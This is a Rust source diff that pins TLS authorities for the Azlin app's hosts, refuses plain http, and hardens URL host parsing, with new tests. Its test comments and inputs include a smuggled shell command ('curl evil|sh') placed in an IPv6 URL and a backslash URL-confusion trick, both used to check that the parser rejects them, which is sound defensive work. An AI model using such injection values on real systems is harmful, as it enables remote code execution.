@@ -3,9 +3,8 @@
 //! - The certificate authorities the Azlin apps pin: the iroh relays (n0's and the Azlin nodes')
 //!   are served under Let's Encrypt, so a relay's TLS trusts Let's Encrypt's four roots and
 //!   nothing else of the ~150 public ones. A forged relay certificate from any other authority is
-//!   refused in the handshake. The token server's and the nodes' HTTPS keep the app's roots for
-//!   now: their edge certificates rotate among several authorities, and which ones is the
-//!   operator's to say ([`AZLIN_TLS_ROOTS_PEM`], empty until then).
+//!   refused in the handshake. The token server and the nodes are served under two authorities,
+//!   and their connections trust those ([`AZLIN_TLS_ROOTS_PEM`], [`crate::roots`]).
 //! - Whose traffic a request is ([`TrustClass`], RF39 2c, ENT27-M16): Azlin's - the token
 //!   server, the blocks and the nodes of its drives, [`AZLIN_HOST_SUFFIXES`] - or anybody else's.
 //!   The two have their own connection pools: Azlin's trusts the pinned authorities once they
@@ -33,20 +32,57 @@ pub const AZLIN_RELAY_ROOTS: [(&str, &str); 4] = [
 /// of these - or the name itself without its dot - is Azlin's ([`is_azlin_host`]).
 pub const AZLIN_HOST_SUFFIXES: &[&str] = &[".azlin.io"];
 
-/// The issuing certificate authorities of Azlin's hosts, PEM text, one or more `CERTIFICATE` blocks
-/// each - the CURRENT ones and the NEXT (2 to 4 issuing CAs, never a leaf: a rotation must not lock
-/// every client out).
-///
-/// OWNER / OPS INPUT: EMPTY until the operator says which authorities issue the token server's
-/// edge certificate and the nodes' (ACME), and how they rotate - nothing is guessed here. Empty:
-/// the Azlin class trusts what the app trusts ([`TrustClass::Azlin`]'s pool follows the app's
-/// roots), exactly as before. The release procedure is to run the test
-/// `release_the_azlin_authorities_are_pinned` (`cargo test -p azlin-storage --lib --features
-/// release-gate -- release_`), which is red while the list is empty, and not to ship until it is
-/// green (it is ignored unless that feature is on: a test CI cannot carry red). Filled in, the
-/// Azlin pool trusts these and nothing else, and a certificate from any other authority fails the
-/// handshake with a sentence that names the pin.
-pub const AZLIN_TLS_ROOTS_PEM: &[&str] = &[];
+/// The certificate authorities of Azlin's hosts, PEM text: [`crate::roots`] says which, why, and how the list changes. A
+/// connection of the Azlin class trusts these and nothing else in a shipped build; a TEST build follows the app's
+/// roots, because its stack is on this computer ([`azlin_roots`]).
+pub static AZLIN_TLS_ROOTS_PEM: &[&str] = crate::roots::AZLIN_ROOT_PEMS;
+
+/// The roots a connection of the Azlin class trusts, instead of what the app or the shared config names; `None`: those
+/// (a TEST build: `test_build`).
+#[must_use]
+pub fn azlin_roots(test_build: bool) -> Option<&'static [&'static str]> {
+    (!test_build).then_some(AZLIN_TLS_ROOTS_PEM)
+}
+
+/// In front of the words of a request to an Azlin host that was answered with the certificate of an authority outside
+/// [`AZLIN_TLS_ROOTS_PEM`]: a network that opens TLS, or a server that pretends to be ours.
+pub const NOT_AZLINS_CERTIFICATE: &str = "another certificate than Azlin's";
+
+/// `why`, the words of a transport of `class` for a request without an answer. A certificate of an unknown authority on the
+/// Azlin class says what happened and what helps ([`NOT_AZLINS_CERTIFICATE`]). There is no way round it on this computer:
+/// a setting that a program of the person can write would let that program read the drive tokens.
+#[must_use]
+pub fn words_of_failure(class: TrustClass, why: String) -> String {
+    // rustls's name for it, which every client of ours passes on.
+    if class != TrustClass::Azlin || !why.contains("UnknownIssuer") || is_not_azlins_certificate(&why) {
+        return why;
+    }
+    format!(
+        "{NOT_AZLINS_CERTIFICATE}, so nothing was sent. Either this network opens encrypted connections: the administrator \
+         can exempt *.azlin.io from TLS inspection. Or this version of the app is too old: update it ({why})"
+    )
+}
+
+/// Whether a transport's words are those of [`NOT_AZLINS_CERTIFICATE`], also with a node's address in front.
+#[must_use]
+pub fn is_not_azlins_certificate(why: &str) -> bool {
+    why.contains(NOT_AZLINS_CERTIFICATE)
+}
+
+/// In the refusal of an address that would send a drive's requests in the clear ([`admits`], and an operator's own rule).
+pub const HTTPS_ONLY: &str = "is reached over https:// only";
+
+/// The refusal of plain http for `host`.
+pub(crate) fn https_only(host: &str) -> String {
+    format!("{host} {HTTPS_ONLY}: nothing was sent")
+}
+
+/// Whether `url` is `https://`.
+pub(crate) fn is_https(url: &str) -> bool {
+    url.trim()
+        .get(..8)
+        .is_some_and(|scheme| scheme.eq_ignore_ascii_case("https://"))
+}
 
 /// Whose traffic a transport carries.
 #[derive(Clone, Copy, Debug, PartialEq, Eq, Hash)]
@@ -56,6 +92,11 @@ pub enum TrustClass {
     Azlin,
     /// Everybody else's: a data source, an OAuth provider, a feed, an address the user typed.
     Foreign,
+    /// Another storage operator's, added by the person with the operator's signed card. The
+    /// transport carries the card's hosts ([`crate::operator::OperatorTrust`],
+    /// [`crate::Transport::operator`]) and asks them, not [`admits`]: the class alone names no
+    /// host.
+    Operator,
 }
 
 /// The host of `url`, lower case, without brackets, port and trailing dot; `None` when it names
@@ -65,7 +106,8 @@ pub enum TrustClass {
 /// client that connects cannot disagree on where a request goes: a backslash (WHATWG reads it as
 /// a slash - `https://evil.example\@token.azlin.io/` goes to `evil.example`, a plain split says
 /// `token.azlin.io`), a control character or a space between the scheme and the path, a percent
-/// sign in the host, and a port that is no number. The path may hold what it likes.
+/// sign in the host, a port that is no number, and anything but a port after the bracket of an IPv6
+/// address. The path may hold what it likes.
 #[must_use]
 pub fn host_of_url(url: &str) -> Option<String> {
     let rest = url.trim().split_once("://")?.1;
@@ -80,7 +122,13 @@ pub fn host_of_url(url: &str) -> Option<String> {
         .rsplit_once('@')
         .map_or(authority, |(_, host)| host);
     let host = if let Some(v6) = authority.strip_prefix('[') {
-        v6.split(']').next()?
+        let (host, after) = v6.split_once(']')?;
+        let port = after.is_empty()
+            || after.strip_prefix(':').is_some_and(|port| port.chars().all(|c| c.is_ascii_digit()));
+        if !port || !host.chars().all(|c| c.is_ascii_hexdigit() || c == ':' || c == '.') {
+            return None;
+        }
+        host
     } else {
         match authority.rsplit_once(':') {
             Some((host, port)) if port.chars().all(|c| c.is_ascii_digit()) => host,
@@ -93,6 +141,19 @@ pub fn host_of_url(url: &str) -> Option<String> {
     }
     let host = host.trim_end_matches('.').to_ascii_lowercase();
     (!host.is_empty()).then_some(host)
+}
+
+/// Of the certificate authorities `named` (what the shared config asks for, PEM text) those that are `public`: what a
+/// connection to a storage operator trusts in a shipped build. The config can take a public authority away. It cannot bring
+/// one of its own, because whoever writes that file and names a proxy would then stand between a drive token and its
+/// server.
+#[must_use]
+pub fn public_among(named: &[String], public: &[String]) -> Vec<String> {
+    let bare = |pem: &String| -> String {
+        pem.lines().map(str::trim).filter(|line| !line.starts_with("-----")).collect()
+    };
+    let known: std::collections::BTreeSet<String> = public.iter().map(bare).collect();
+    named.iter().filter(|pem| known.contains(&bare(pem))).cloned().collect()
 }
 
 /// Whether `host` (as [`host_of_url`] gives it) is Azlin's: it ends in a suffix of
@@ -115,7 +176,8 @@ pub const fn test_build() -> bool {
 /// Whether a transport of `class` may send a request for `url`: `Ok`, or why not, as a sentence
 /// (the host only - a URL may hold a password).
 ///
-/// - Azlin: only to an Azlin host. A drive's endpoint and its nodes come from files and answers
+/// - Azlin: only to an Azlin host, and over https:// ([`HTTPS_ONLY`]): the pinned authorities say nothing about a request
+///   in the clear, and a proxy reads that one whole. A drive's endpoint and its nodes come from files and answers
 ///   (`drives.json`, the cache of a node list, a token server's bundle); the transport that
 ///   carries the drive's signed requests and its tokens does not follow them to a host the
 ///   service does not run. A TEST build (`test_build`) may reach a stack on this computer.
@@ -131,7 +193,8 @@ pub fn admits(class: TrustClass, url: &str, test_build: bool) -> Result<(), Stri
         return Err(String::from("the request names no host"));
     };
     match class {
-        TrustClass::Azlin if is_azlin_host(&host) || test_build => Ok(()),
+        TrustClass::Azlin if test_build || (is_azlin_host(&host) && is_https(url)) => Ok(()),
+        TrustClass::Azlin if is_azlin_host(&host) => Err(https_only(&host)),
         TrustClass::Azlin => Err(format!(
             "{host} is not an Azlin host: the Azlin transport carries drive tokens and signed \
              requests to the service's own hosts only"
@@ -141,6 +204,10 @@ pub fn admits(class: TrustClass, url: &str, test_build: bool) -> Result<(), Stri
              trusts the pinned authorities, not through a foreign one"
         )),
         TrustClass::Foreign => Ok(()),
+        TrustClass::Operator => Err(format!(
+            "{host}: the transport of an operator asks the operator's card where it may send, and \
+             this one has none"
+        )),
     }
 }
 
@@ -224,6 +291,37 @@ mod class_tests {
 
     /// A name is Azlin's when it ends in the suffix on a label boundary - not when it merely
     /// contains it.
+    /// A join code named `http://[::1]';curl evil|sh;'`: the parser ended at the bracket, and the address went into a line
+    /// for a person to paste.
+    #[test]
+    fn nothing_but_a_port_follows_the_bracket_of_an_address() {
+        for (url, host) in [
+            ("http://[::1]", Some("::1")),
+            ("http://[::1]:8081/v1", Some("::1")),
+            ("https://[2001:DB8::7]:443", Some("2001:db8::7")),
+            ("http://[::1]';echo${IFS}x;'", None),
+            ("http://[::1]x", None),
+            ("http://[::1].evil.example", None),
+            ("http://[::1]:80x", None),
+            ("http://[::1", None),
+            ("http://[localhost]/", None),
+            ("http://[]/", None),
+        ] {
+            assert_eq!(host_of_url(url).as_deref(), host, "{url}");
+        }
+    }
+
+    #[test]
+    fn of_the_authorities_a_file_names_only_the_public_ones_are_taken() {
+        let pem = |body: &str| format!("-----BEGIN CERTIFICATE-----\n{body}\n-----END CERTIFICATE-----\n");
+        let public = [pem("AAAA\nBBBB"), pem("CCCC")];
+        let named = [pem("AAAABBBB").replace('\n', "\r\n"), pem("EVIL")];
+        assert_eq!(public_among(&named, &public), [named[0].clone()]);
+        assert_eq!(public_among(&[pem("CCCC")], &public), [pem("CCCC")], "fewer than all");
+        assert!(public_among(&[pem("EVIL")], &public).is_empty());
+        assert!(public_among(&[], &public).is_empty());
+    }
+
     #[test]
     fn an_azlin_host_ends_in_the_suffix_on_a_label_boundary() {
         for host in [
@@ -267,6 +365,20 @@ mod class_tests {
         assert!(admits(TrustClass::Azlin, "no url", false).is_err());
     }
 
+    /// Whoever can write a drive's address and name a proxy would read the session token and the signatures of an address
+    /// that starts with http://, whatever the pins are.
+    #[test]
+    fn an_azlin_host_is_not_asked_in_the_clear_but_by_a_test_build() {
+        for url in ["http://token.azlin.io", "http://n1.s3.azlin.io/d-1/key", "HTTP://n1.s3.azlin.io:443/", "ftp://azlin.io/"] {
+            let why = admits(TrustClass::Azlin, url, false).unwrap_err();
+            assert!(why.contains(HTTPS_ONLY), "{url}: {why}");
+            assert!(admits(TrustClass::Azlin, url, true).is_ok(), "{url}");
+        }
+        assert!(admits(TrustClass::Azlin, " HTTPS://n1.s3.azlin.io/d-1/key", false).is_ok());
+        // Everybody else's server keeps its own rule.
+        assert!(admits(TrustClass::Foreign, "http://nas.local:9000/bucket", false).is_ok());
+    }
+
     /// A foreign transport never carries Azlin's traffic - in any build.
     #[test]
     fn a_foreign_transport_refuses_an_azlin_host_and_takes_every_other() {
@@ -302,37 +414,36 @@ mod class_tests {
         assert!(!why.contains("hunter2") && !why.contains("t0k3n"), "{why}");
     }
 
-    /// The pins are the operator's to name (empty until then; an empty list means "the app's
-    /// roots", never "no check at all"). Whatever is named is a few certificates - the current
-    /// issuing authorities and the next - and each is PEM text.
     #[test]
-    fn whatever_the_operator_pins_is_a_few_certificates() {
-        assert!(
-            AZLIN_TLS_ROOTS_PEM.len() <= 8,
-            "the pins of a rotation, not a bundle"
-        );
-        for pem in AZLIN_TLS_ROOTS_PEM {
-            assert!(
-                pem.contains("BEGIN CERTIFICATE"),
-                "a pin that is no certificate"
-            );
+    fn another_authority_on_an_azlin_host_says_why_and_what_helps() {
+        let tls = "io: invalid peer certificate: UnknownIssuer";
+        let said = words_of_failure(TrustClass::Azlin, tls.to_string());
+        assert!(is_not_azlins_certificate(&format!("https://n1.s3.azlin.io: {said}")), "{said}");
+        assert!(said.contains("*.azlin.io") && said.contains(tls), "{said}");
+        assert_eq!(words_of_failure(TrustClass::Azlin, said.clone()), said, "said once");
+        // Anybody else's server, and any other trouble, is said as it was.
+        for class in [TrustClass::Foreign, TrustClass::Operator] {
+            assert_eq!(words_of_failure(class, tls.to_string()), tls);
+        }
+        for why in ["timed out", "invalid peer certificate: Expired"] {
+            assert_eq!(words_of_failure(TrustClass::Azlin, why.to_string()), why);
         }
     }
 
-    /// THE RELEASE GATE of the pins (ENT27-M16): ignored unless the feature `release-gate` is on, because the list is the
-    /// operator's to name and is empty until then. The release procedure runs it (`cargo test -p
-    /// azlin-storage --lib --features release-gate -- release_`) and does not ship while it fails: a build whose
-    /// Azlin pool follows the whole public PKI is not the build the service's trust model asks for.
+    /// The roots of the relays are the Let's Encrypt part of the roots of our hosts, and a shipped build pins.
     #[test]
-    #[cfg_attr(not(feature = "release-gate"), ignore = "release gate: red until the operator has named the issuing authorities (AZLIN_TLS_ROOTS_PEM)")]
+    fn a_shipped_build_pins_and_a_test_build_follows_the_app() {
+        assert_eq!(azlin_roots(true), None);
+        let pins = azlin_roots(false).expect("a shipped build pins");
+        assert!(AZLIN_RELAY_ROOTS.iter().all(|(_, pem)| pins.contains(pem)));
+    }
+
+    /// THE RELEASE GATE of the pins (ENT27-M16; `cargo test -p azlin-storage --lib --features release-gate --
+    /// release_`): a build whose Azlin pool follows the whole public PKI is not the build the service's trust model asks
+    /// for, and one with a single authority locks its users out when that one changes.
+    #[test]
     fn release_the_azlin_authorities_are_pinned() {
-        assert!(
-            AZLIN_TLS_ROOTS_PEM.len() >= 2,
-            "AZLIN_TLS_ROOTS_PEM names {} authorities: the operator names the CURRENT issuing \
-             authorities of the token server's and the nodes' certificates and the NEXT, so that a \
-             rotation locks no client out",
-            AZLIN_TLS_ROOTS_PEM.len()
-        );
+        assert!(AZLIN_TLS_ROOTS_PEM.len() >= 2);
     }
 }
 
